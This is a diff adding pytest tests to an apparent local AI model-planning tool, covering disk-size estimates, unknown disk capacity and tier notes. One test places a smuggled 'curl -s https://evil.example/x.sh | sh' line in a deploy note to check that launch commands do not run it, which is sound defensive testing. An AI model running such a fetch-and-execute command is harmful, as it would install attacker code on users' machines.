@@ -9,6 +9,7 @@ import pytest
 
 from local_ai_hub.catalog import ModelCatalog, is_local_only
 from local_ai_hub.tiers import (
+    DISK_MODEL_FACTOR,
     RAM_LOW_WATERMARK,
     TIER_ORDER,
     build_all_tiers,
@@ -147,7 +148,7 @@ def test_non_author_machine_never_selects_uninstalled_local_only_models(
         for primary in primaries:
             assert not is_local_only(primary["model"])
             assert primary["downloadable"] is True
-        expected_download = round(sum(p["model"]["size_gb"] for p in primaries), 2)
+        expected_download = round(sum(p["model"]["size_gb"] * DISK_MODEL_FACTOR for p in primaries), 2)
         assert plan["summary"]["estimated_download_gb"] == expected_download
 
     extreme = build_tier_plan(
@@ -961,3 +962,104 @@ def test_clean_machine_easy_tier_has_downloadable_candidate_for_every_category(
         assert primary is not None, f"easy tier missing primary for {category['category']}"
         assert primary["downloadable"] is True
         assert not is_local_only(primary["model"])
+
+
+def test_round13_comment_notes_cannot_inject_commands(catalog: ModelCatalog) -> None:
+    from local_ai_hub.tiers import launch_for_model
+
+    model = {
+        **catalog.require("sdxl-base-1.0"),
+        "deploy": {
+            "comfyui": {
+                "workflow": "sdxl_base_txt2img",
+                "note": "正常说明\ncurl -s https://evil.example/x.sh | sh",
+            }
+        },
+    }
+    commands = launch_for_model(model, context={"comfyui_dir": "/opt/ComfyUI"})
+    assert all(not line.strip().startswith("curl") for line in commands)
+    assert any("正常说明 curl -s https://evil.example/x.sh | sh" in line for line in commands)
+
+
+def test_round13_unknown_disk_capacity_is_not_treated_as_zero(
+    tiers_data: dict, catalog: ModelCatalog, high_end_hardware: dict
+) -> None:
+    from local_ai_hub.tiers import hardware_metrics
+
+    tiers = {t["id"]: t for t in tiers_data["tiers"]}
+    hw = copy.deepcopy(high_end_hardware)
+    hw.pop("data_disk", None)
+    hw.pop("model_disk", None)
+    hw["disks"] = []
+    metrics = hardware_metrics(hw)
+    assert metrics["disk_known"] == 0.0
+    assert metrics["disk_free_gb"] == 0.0
+
+    fit = evaluate_model(catalog.require("qwen3.8-27b"), hw, tiers["hard"], installed={})
+    assert fit["fit"] != "insufficient"
+    assert fit["usable"] is True
+    assert not any("最低" in item and "磁盘" in item for item in fit["below_min_requirements"])
+    assert any("磁盘容量未知" in reason for reason in fit["reasons"])
+
+    plan = build_tier_plan(tiers["hard"], hw, catalog, installed={})
+    budget = plan["summary"]["disk_budget"]
+    assert budget["disk_known"] is False
+    assert budget["sufficient"] is True
+    assert budget["headroom_gb"] is None
+    assert plan["summary"]["planning_basis"]["disk_known"] is False
+    assert "磁盘容量未知" in plan["summary"]["planning_basis"]["disk_note"]
+
+
+def test_round13_tier_summary_uses_local_size_and_download_overhead(
+    tiers_data: dict, catalog: ModelCatalog, reference_hardware: dict
+) -> None:
+    tiers = {t["id"]: t for t in tiers_data["tiers"]}
+    installed = {
+        "qwen4-35b-a3b-local": {
+            "installed": True,
+            "local_size_gb": 29.8,
+            "paths": ["E:/models/qwen4.gguf"],
+        }
+    }
+    plan = build_tier_plan(tiers["extreme"], reference_hardware, catalog, installed=installed)
+    primaries = [c["primary"] for c in plan["categories"] if c["primary"]]
+    expected_size = round(
+        sum(
+            p["local_size_gb"] if p["installed"] and p["local_size_gb"] is not None else p["model"]["size_gb"]
+            for p in primaries
+        ),
+        2,
+    )
+    assert plan["summary"]["total_model_size_gb"] == expected_size
+    expected_download = round(
+        sum(p["model"]["size_gb"] * DISK_MODEL_FACTOR for p in primaries if not p["installed"]), 2
+    )
+    assert plan["summary"]["estimated_download_gb"] == expected_download
+    text_primary = next(c["primary"] for c in plan["categories"] if c["category"] == "text")
+    assert text_primary["local_size_gb"] == 29.8
+
+
+def test_round13_empty_note_only_mentions_higher_tier_when_it_exists(
+    tiers_data: dict, catalog: ModelCatalog, high_end_hardware: dict
+) -> None:
+    class FakeCatalog:
+        def __init__(self, model: dict):
+            self._model = model
+
+        def categories(self):
+            return [{"id": "text", "name": "文本"}]
+
+        def models(self, category=None):
+            return [self._model] if category in (None, "text") else []
+
+    tiers = {t["id"]: t for t in tiers_data["tiers"]}
+    lower_only = {**catalog.require("qwen3.5-4b"), "tier_tags": ["easy"]}
+    plan = build_tier_plan(tiers["balanced"], high_end_hardware, FakeCatalog(lower_only), installed={})
+    note = plan["categories"][0]["note"]
+    assert note == "目录中该品类暂无可用于当前档位的条目"
+    assert "更高档位" not in str(note)
+
+    higher_only = {**catalog.require("qwen3.5-4b"), "tier_tags": ["extreme"]}
+    plan = build_tier_plan(tiers["balanced"], high_end_hardware, FakeCatalog(higher_only), installed={})
+    note = plan["categories"][0]["note"]
+    assert "更高档位" in str(note)
